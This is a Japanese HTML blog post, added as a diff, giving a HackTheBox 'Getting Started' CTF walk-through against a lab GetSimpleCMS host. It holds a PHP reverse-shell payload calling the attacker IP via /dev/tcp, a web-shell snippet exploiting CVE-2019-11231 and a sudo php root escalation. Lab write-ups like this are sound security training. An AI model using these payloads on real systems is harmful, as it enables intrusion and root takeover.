@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="Walk-through: HTB - Getting Started" />
+  <meta name="keywords" content="HTB, Walk-through, CTF, Security, セキュリティ, Penetration, Test, vi, リバースシェル, GTFOBins" />
+  <meta n人のe="author" content="ROY OZAKI">
+  <title>Walk-through: HTB - Getting Started</title>
+  <!-- OGP (Open Graph Protocol) for X/Twitter etc -->
+  <meta property="og:title" content="Walk-through: HTB - Getting Started" />
+  <meta property="og:description" content="Very Easy, FTP, nmap" />
+  <meta property="og:image" content="https://tech.royozaki.net/tech/jp/HTB_vaccine_top.png" />
+  <meta property="og:url" content="https://tech.royozaki.net/tech/jp/writeup_HTB_Vaccine.html" />
+  <meta property="og:type" content="article" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <!-- Google's supporting meta tags below -->
+  <meta name="description" content="Walk-through: HTB - Getting Started" />
+  <meta name="robots" content="max-snippet:-1, max-image-preview:large, max-video-preview:-1" />
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <!-- Google Adsense -->
+  <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-6593327951155350" crossorigin="anonymous"></script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-TKS9L511D0"></script>
+  <script>
+        window.dataLayer = window.dataLayer || [];
+            function gtag(){dataLayer.push(arguments);}
+        gtag('js', new Date());
+
+        gtag('confiTKS9L511D0');
+  </script>
+  <style>
+    body {
+      font-family: 'Consolas', 'Segoe UI', monospace;
+      background-color: #0f111a;
+      color: #e0e0e0;
+      margin: 0;
+      padding: 0;
+    }
+
+    header {
+      margin-bottom: 2rem;
+    }
+
+    .header-image {
+      width: 100%;
+     max-width: 1200px;
+      height: auto;
+      max-height: 400px;
+      display: block;
+      margin: 0 auto;
+      object-fit: contain;
+    }
+
+    main {
+      max-width: 880px;
+      margin: 0 auto;
+      padding: 2rem;
+      background-color: #1a1c29;
+      border-left: 6px solid #ff9900;
+      box-shadow: 0 0 20px rgba(255, 153, 0, 0.2);
+    }
+
+    h1, h2 {
+      color: #ff9900;
+    }
+
+    h1 {
+      font-size: 1.8em;
+      margin-top: 0;
+    }
+
+    h2 {
+      margin-top: 2rem;
+      font-size: 1.4em;
+      border-bottom: 1px dashed #ff9900;
+      padding-bottom: 0.2em;
+    }
+
+    p, ul {
+      font-size: 1em;
+      line-height: 1.8;
+    }
+
+    ul {
+      padding-left: 1.5em;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin-top: 1rem;
+      background-color: #13141f;
+    }
+
+    th, td {
+      border: 1px solid #ff9900;
+      padding: 0.75em;
+    }
+
+    th {
+      background-color: #ff9900;
+      color: #000;
+    }
+
+    code, pre {
+      background: #111318;
+      color: #ff9900;
+      padding: 1em;
+      border-radius: 5px;
+      display: block;
+      overflow-x: auto;
+      font-size: 0.95em;
+      margin-top: 1em;
+    }
+
+    .note {
+      background-color: #20252e;
+      border-left: 5px solid #ffeb3b;
+      padding: 1em;
+      margin: 1.5em 0;
+      color: #fff9c4;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <!--<image src="./HTB_vaccine_top.png" alt="HTB - Vaccine" class="header-image" />-->
+  </header>
+  <main>
+    <h1>HackTheBox Module — Getting Started: Knowledge Check Walk-through</h1>
+    <p><strong>2025.06.10</strong></p>
+
+
+
+    <h2>はじめに</h2>
+    <p>こんにちは。CTF初心者のロイといいます。<br>
+    今回は HTB の Penetration Tester PathのGetting Started: Knowledge Checkを解いたので、Walk-throughを残しておきます。<br>
+    解法だけでなく、なるべく思考の過程を残したいと思っていますので、ご参考になれば幸いです。</p>
+    
+    <p>
+      <strong>Attacker:</strong> 10.10.15.239<br>
+      <strong>Target:</strong> 10.129.115.229
+    </p>
+
+    <h2>1. ポートスキャンと初期調査</h2>
+    <pre>
+    └─$ nmap -sC -sV -Pn 10.129.115.229
+    Starting Nmap 7.95 ( https://nmap.org ) at 2025-06-10 16:47 JST
+    Nmap scan report for 10.129.115.229
+    Host is up (0.76s latency).
+    Not shown: 998 closed tcp ports (reset)
+    PORT   STATE SERVICE VERSION
+    22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.1 (Ubuntu Linux; protocol 2.0)
+    80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+    |_http-title: Welcome to GetSimple! - gettingstarted
+    | http-robots.txt: 1 disallowed entry 
+    |_/admin/
+    Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+    </pre>
+    <p>22番(SSH)と80番(HTTP)が開いています。robots.txtで/admin/が隠されています。</p>
+
+    <h2>2. サイト調査とユーザー情報の発見</h2>
+    <ul>
+      <li>http://10.129.115.229/robots.txt で <code>/admin/</code> ディレクトリが判明</li>
+      <li>http://10.129.115.229/admin/ でログインページを発見</li>
+      <li>gobusterでディレクトリ列挙
+        <pre>
+    /index.php            (Status: 200)
+    /data                 (Status: 301)
+    /admin                (Status: 301)
+    /plugins              (Status: 301)
+    /theme                (Status: 301)
+        </pre>
+      </li>
+      <li>gettingstarted.htbがドメインのようなので、/etc/hostsに追加
+        <pre>
+    10.129.115.229 gettingstarted.htb
+        </pre>
+      </li>
+      <li>http://gettingstarted.htb/data/users/admin.xml で管理者情報を発見
+        <pre>
+    &lt;USR&gt;admin&lt;/USR&gt;
+    &lt;PWD&gt;d033e22ae348aeb5660fc2140aec35850c4da997&lt;/PWD&gt;
+        </pre>
+      </li>
+    </ul>
+    <p>このハッシュはSHA-1で、値は「admin」でした。</p>
+
+    <h2>3. 管理者ログインとバージョン特定</h2>
+    <ul>
+      <li>admin/admin でログイン成功</li>
+      <li>管理画面で GetSimpleCMS ver. 3.3.15 を確認</li>
+    </ul>
+
+    <h2>4. 脆弱性調査とRCEの実行</h2>
+    <ul>
+      <li>バージョンに既知のRCE脆弱性（CVE-2019-11231）あり</li>
+      <li>管理画面の <code>theme-edit.php</code> から <code>template.php</code> を編集し、下記コードを挿入
+        <pre>
+    &lt;?php system("id"); ?&gt;
+        </pre>
+      </li>
+      <li>トップページを開くと <code>uid=33(www-data)</code> などが表示され、RCE成功</li>
+    </ul>
+
+    <h2>5. リバースシェル取得</h2>
+    <ul>
+      <li>template.php にリバースシェルコードを挿入
+        <pre>
+    &lt;?php exec("/bin/bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.15.239/4499 0&gt;&amp;1'");?&gt;
+        </pre>
+      </li>
+      <li>攻撃端末で <code>nc -lvnp 4499</code> を実行し、接続を待つ</li>
+      <li>接続成功し、www-data権限のシェルを取得</li>
+      <li>python3でシェルをアップグレード
+        <pre>
+    python3 -c "import pty;pty.spawn('/bin/bash')"
+    # Ctrl+z でバックグラウンド化
+    stty raw -echo; fg
+    export TERM=xterm-256color
+    export SHELL=bash
+        </pre>
+      </li>
+    </ul>
+
+    <h2>6. フラグ取得</h2>
+    <ul>
+      <li>user.txtの取得
+        <pre>
+    www-data@gettingstarted:/var/www/html$ cat /home/mrb3n/user.txt
+        </pre>
+      </li>
+    </ul>
+
+    <h2>7. 権限昇格とrootフラグ</h2>
+    <ul>
+      <li><code>sudo -l</code> で <code>/usr/bin/php</code> をパスワードなしで実行可能
+        <pre>
+    User www-data may run the following commands on gettingstarted:
+        (ALL : ALL) NOPASSWD: /usr/bin/php
+        </pre>
+      </li>
+      <li>GTFOBinsを参考にroot.txtを取得
+        <pre>
+    CMD="cat /root/root.txt"
+    sudo php -r "system('$CMD');"
+        </pre>
+      </li>
+    </ul>
+
+    <h2>まとめ</h2>
+    <ul>
+      <li>nmapでサービス調査</li>
+      <li>管理者情報を発見しログイン</li>
+      <li>既知のRCE脆弱性を利用しリバースシェル取得</li>
+      <li>sudo権限でrootフラグも取得</li>
+    </ul>
+    <p>お疲れ様でした！</p>
+
+  </main>
+  <div>
+    <div class="site-title"><a href="https://tech.royozaki.net/tech/jp/" rel="home">TECH BLOG BY OZAKI</a></div>
+  </div>
+  <footer>
+    <p>&copy; 2025 ROY OZAKI. All rights reserved.</p>
+  </footer>
+</body>
+</html>
